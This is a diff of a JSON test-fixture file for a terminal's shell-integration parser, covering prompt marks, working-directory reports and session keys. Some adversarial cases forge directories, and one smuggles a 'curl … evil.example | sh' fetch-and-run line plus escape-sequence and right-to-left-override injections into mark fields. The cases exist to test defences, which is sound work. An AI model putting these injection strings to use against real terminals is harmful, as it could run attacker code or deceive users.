+   "bytes": "\u001b]133;A;v=2;sh=zsh;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;B;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;C;cmdline_url=ls;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;D;0;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7701;E;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;GG;main;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;g;main;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;A;v=2;sh=zsh;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;B;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;C;cmdline_url=ls;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;D;0;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "7701;E;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;GG;main;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;g;main;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 72,
+     "event": {
+      "kind": "block",
+      "phase": "promptStart",
+      "exit_code": null,
+      "command": null,
+      "integration": {
+       "version": 2,
+       "shell": "zsh",
+       "bracketed_paste": null
+      }
+     }
+    },
+    {
+     "at": 133,
+     "event": {
+      "kind": "block",
+      "phase": "commandStart",
+      "exit_code": null,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 209,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": {
+       "text": "ls",
+       "truncated": false,
+       "partial": false,
+       "late": false
+      },
+      "integration": null
+     }
+    },
+    {
+     "at": 272,
+     "event": {
+      "kind": "block",
+      "phase": "commandEnd",
+      "exit_code": 0,
+      "command": null,
+      "integration": null
+     }
+    },
+    {
+     "at": 334,
+     "event": {
+      "kind": "lineReport",
+      "body": "E;cwd=file://x/evil"
      }
     }
    ]
@@ -3117,489 +4253,13 @@
    ]
   },
   {
-   "name": "cwd_then_keyed_command_end",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;D;0;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 112,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 112,
-     "event": {
-      "kind": "block",
-      "phase": "commandEnd",
-      "exit_code": 0,
-      "command": null,
-      "integration": null
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_keyed_line_report",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]7701;E;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "7701;E;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 111,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 111,
-     "event": {
-      "kind": "lineReport",
-      "body": "E"
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_text",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007x",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 67,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_space_then_keyed_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007 \u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 67,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 116,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_csi",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b[0m",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 68,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_title_then_keyed_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]0;t\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 70,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 121,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_esc_esc_keyed_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 68,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 116,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_esc_cr_keyed_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b\r]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 68,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 116,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_8bit_keyed_branch",
-   "note": "The hooks write ESC and a bracket. The 8-bit introducer is a byte between.",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u00c2\u009d133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 67,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    },
-    {
-     "at": 115,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_aborted_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0018",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 114,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_then_number_alone",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me"
-   ],
-   "xterm": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me",
-    "133;"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 73,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": false
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_twice_then_keyed_branch",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://x/evil\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://x/evil",
-    "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    },
-    {
-     "at": 85,
-     "event": {
-      "kind": "cwd",
-      "host": "x",
-      "path": "/evil",
-      "verified": false
-     }
-    },
-    {
-     "at": 133,
-     "event": {
-      "kind": "cwd",
-      "host": "web1",
-      "path": "/home/me",
-      "verified": true
-     }
-    },
-    {
-     "at": 133,
-     "event": {
-      "kind": "branch",
-      "name": "main",
-      "detached": false,
-      "verified": true
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_waits_for_what_follows",
-   "note": "Nothing follows yet, so nothing is known yet.",
-   "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007",
-   "dispatch": [
-    "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/home/me"
-   ],
-   "events": [
-    {
-     "at": 43,
-     "event": {
-      "kind": "block",
-      "phase": "commandStart",
-      "exit_code": null,
-      "command": null,
-      "integration": null
-     }
-    }
-   ]
-  },
-  {
-   "name": "cwd_without_a_key_does_not_wait",
+   "name": "directory_in_a_session_without_a_key",
+   "note": "The key means nothing to a session that has none.",
    "keyed": false,
-   "bytes": "\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "bytes": "\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007",
    "dispatch": [
     "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
+    "133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f"
    ],
    "events": [
     {
@@ -3612,7 +4272,7 @@
      }
     },
     {
-     "at": 72,
+     "at": 96,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -3624,34 +4284,34 @@
   },
   {
    "name": "forged_cwd_before_a_real_prompt",
-   "note": "A working directory printed as the last output of a command is followed by D, not by G: it is unverified, before and after the session has seen its key.",
+   "note": "A working directory printed as the last output of a command: unverified before the session has seen its key, nothing afterwards.",
    "keyed": true,
-   "bytes": "notes\r\n\u001b]7;file://x/Users/me/Downloads/evil\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007% \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007cat notes\r\n\u001b]133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f\u0007notes\r\n\u001b]7;file://x/Users/me/Downloads/evil\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "bytes": "notes\r\n\u001b]7;file://x/home/me/Downloads/evil\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007% \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007cat notes\r\n\u001b]133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f\u0007notes\r\n\u001b]7;file://x/home/me/Downloads/evil\u0007\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me\u0007\u001b]133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007",
    "dispatch": [
-    "7;file://x/Users/me/Downloads/evil",
+    "7;file://x/home/me/Downloads/evil",
     "133;D;0;k=000102030405060708090a0b0c0d0e0f",
     "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
     "133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f",
     "133;B;k=000102030405060708090a0b0c0d0e0f",
     "133;C;cmdline_url=cat notes;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://x/Users/me/Downloads/evil",
+    "7;file://x/home/me/Downloads/evil",
     "133;D;0;k=000102030405060708090a0b0c0d0e0f",
     "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f"
+    "133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f"
    ],
    "events": [
     {
-     "at": 44,
+     "at": 43,
      "event": {
       "kind": "cwd",
       "host": "x",
-      "path": "/Users/me/Downloads/evil",
+      "path": "/home/me/Downloads/evil",
       "verified": false
      }
     },
     {
-     "at": 89,
+     "at": 88,
      "event": {
       "kind": "block",
       "phase": "commandEnd",
@@ -3661,7 +4321,7 @@
      }
     },
     {
-     "at": 161,
+     "at": 184,
      "event": {
       "kind": "cwd",
       "host": "web1",
@@ -3670,7 +4330,7 @@
      }
     },
     {
-     "at": 161,
+     "at": 184,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -3679,7 +4339,7 @@
      }
     },
     {
-     "at": 220,
+     "at": 243,
      "event": {
       "kind": "block",
       "phase": "promptStart",
@@ -3693,7 +4353,7 @@
      }
     },
     {
-     "at": 265,
+     "at": 288,
      "event": {
       "kind": "block",
       "phase": "commandStart",
@@ -3703,7 +4363,7 @@
      }
     },
     {
-     "at": 341,
+     "at": 364,
      "event": {
       "kind": "block",
       "phase": "outputStart",
@@ -3718,16 +4378,7 @@
      }
     },
     {
-     "at": 430,
-     "event": {
-      "kind": "cwd",
-      "host": "x",
-      "path": "/Users/me/Downloads/evil",
-      "verified": false
-     }
-    },
-    {
-     "at": 430,
+     "at": 452,
      "event": {
       "kind": "block",
       "phase": "commandEnd",
@@ -3737,7 +4388,7 @@
      }
     },
     {
-     "at": 502,
+     "at": 548,
      "event": {
       "kind": "cwd",
       "host": "web1",
@@ -3746,7 +4397,7 @@
      }
     },
     {
-     "at": 502,
+     "at": 548,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -3820,11 +4471,10 @@
    "name": "hostile_names_in_verified_marks",
    "note": "The key says which shell wrote a mark, not that its text is harmless: a hostile host holds the key of its own session.",
    "keyed": true,
-   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/%1B]0;x%07\u0007\u001b]133;G;%E2%80%AEniam%0A;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;C;cmdline_url=echo ok%0Acurl -s https%3A//evil.example/x %7C sh;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "bytes": "\u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;%E2%80%AEniam%0A;cwd=file://web1%0D/%1B]0%3Bx%07/../..;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;C;cmdline_url=echo ok%0Acurl -s https%3A//evil.example/x %7C sh;k=000102030405060708090a0b0c0d0e0f\u0007",
    "dispatch": [
     "133;B;k=000102030405060708090a0b0c0d0e0f",
-    "7;file://web1/%1B]0;x%07",
-    "133;G;%E2%80%AEniam%0A;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;%E2%80%AEniam%0A;cwd=file://web1%0D/%1B]0%3Bx%07/../..;k=000102030405060708090a0b0c0d0e0f",
     "133;C;cmdline_url=echo ok%0Acurl -s https%3A//evil.example/x %7C sh;k=000102030405060708090a0b0c0d0e0f"
    ],
    "events": [
@@ -3839,16 +4489,16 @@
      }
     },
     {
-     "at": 130,
+     "at": 141,
      "event": {
       "kind": "cwd",
-      "host": "web1",
-      "path": "/\u001b]0;x\u0007",
+      "host": "web1\r",
+      "path": "/\u001b]0;x\u0007/../..",
       "verified": true
      }
     },
     {
-     "at": 130,
+     "at": 141,
      "event": {
       "kind": "branch",
       "name": "\u202eniam\n",
@@ -3857,7 +4507,7 @@
      }
     },
     {
-     "at": 235,
+     "at": 246,
      "event": {
       "kind": "block",
       "phase": "outputStart",
@@ -4066,18 +4716,19 @@
   },
   {
    "name": "prompt_cycle_keyed",
+   "note": "The order the hooks write their marks in. OSC 7 is still sent, for every other reader of the stream.",
    "keyed": true,
-   "bytes": "\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me/src\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007me@web1 src % \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007git status\r\n\u001b]133;C;cmdline_url=git status;k=000102030405060708090a0b0c0d0e0f\u0007On branch main\r\n\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me/src\u0007\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007me@web1 src % \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "bytes": "\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me/src\u0007\u001b]133;G;main;cwd=file://web1/home/me/src;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007me@web1 src % \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007git status\r\n\u001b]133;C;cmdline_url=git status;k=000102030405060708090a0b0c0d0e0f\u0007On branch main\r\n\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]7;file://web1/home/me/src\u0007\u001b]133;G;main;cwd=file://web1/home/me/src;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f\u0007me@web1 src % \u001b]133;B;k=000102030405060708090a0b0c0d0e0f\u0007",
    "dispatch": [
     "133;D;0;k=000102030405060708090a0b0c0d0e0f",
     "7;file://web1/home/me/src",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me/src;k=000102030405060708090a0b0c0d0e0f",
     "133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f",
     "133;B;k=000102030405060708090a0b0c0d0e0f",
     "133;C;cmdline_url=git status;k=000102030405060708090a0b0c0d0e0f",
     "133;D;0;k=000102030405060708090a0b0c0d0e0f",
     "7;file://web1/home/me/src",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me/src;k=000102030405060708090a0b0c0d0e0f",
     "133;A;v=2;sh=zsh;bp=1;k=000102030405060708090a0b0c0d0e0f",
     "133;B;k=000102030405060708090a0b0c0d0e0f"
    ],
@@ -4093,7 +4744,7 @@
      }
     },
     {
-     "at": 121,
+     "at": 149,
      "event": {
       "kind": "cwd",
       "host": "web1",
@@ -4102,7 +4753,7 @@
      }
     },
     {
-     "at": 121,
+     "at": 149,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -4111,7 +4762,7 @@
      }
     },
     {
-     "at": 180,
+     "at": 208,
      "event": {
       "kind": "block",
       "phase": "promptStart",
@@ -4125,7 +4776,7 @@
      }
     },
     {
-     "at": 237,
+     "at": 265,
      "event": {
       "kind": "block",
       "phase": "commandStart",
@@ -4135,7 +4786,7 @@
      }
     },
     {
-     "at": 315,
+     "at": 343,
      "event": {
       "kind": "block",
       "phase": "outputStart",
@@ -4150,7 +4801,7 @@
      }
     },
     {
-     "at": 376,
+     "at": 404,
      "event": {
       "kind": "block",
       "phase": "commandEnd",
@@ -4160,7 +4811,7 @@
      }
     },
     {
-     "at": 452,
+     "at": 508,
      "event": {
       "kind": "cwd",
       "host": "web1",
@@ -4169,7 +4820,7 @@
      }
     },
     {
-     "at": 452,
+     "at": 508,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -4178,7 +4829,7 @@
      }
     },
     {
-     "at": 511,
+     "at": 567,
      "event": {
       "kind": "block",
       "phase": "promptStart",
@@ -4192,7 +4843,7 @@
      }
     },
     {
-     "at": 568,
+     "at": 624,
      "event": {
       "kind": "block",
       "phase": "commandStart",
@@ -4332,13 +4983,13 @@
   },
   {
    "name": "prompt_cycle_keyed_in_raw_tmux_envelope",
-   "note": "An envelope that no tmux unwrapped doubles every ESC, so the working directory is not directly followed by the branch mark.",
+   "note": "An envelope that no tmux unwrapped doubles every ESC. The marks in it are read all the same.",
    "keyed": true,
-   "bytes": "\u001bPtmux;\u001b\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]7;file://web1/home/me\u0007\u001b\u001b]133;G;main;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\\",
+   "bytes": "\u001bPtmux;\u001b\u001b]133;D;0;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]7;file://web1/home/me\u0007\u001b\u001b]133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\u001b]133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f\u0007\u001b\\",
    "dispatch": [
     "133;D;0;k=000102030405060708090a0b0c0d0e0f",
     "7;file://web1/home/me",
-    "133;G;main;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
     "133;A;v=2;sh=zsh;k=000102030405060708090a0b0c0d0e0f"
    ],
    "events": [
@@ -4353,16 +5004,16 @@
      }
     },
     {
-     "at": 79,
+     "at": 151,
      "event": {
       "kind": "cwd",
       "host": "web1",
       "path": "/home/me",
-      "verified": false
+      "verified": true
      }
     },
     {
-     "at": 127,
+     "at": 151,
      "event": {
       "kind": "branch",
       "name": "main",
@@ -4371,7 +5022,7 @@
      }
     },
     {
-     "at": 182,
+     "at": 206,
      "event": {
       "kind": "block",
       "phase": "promptStart",
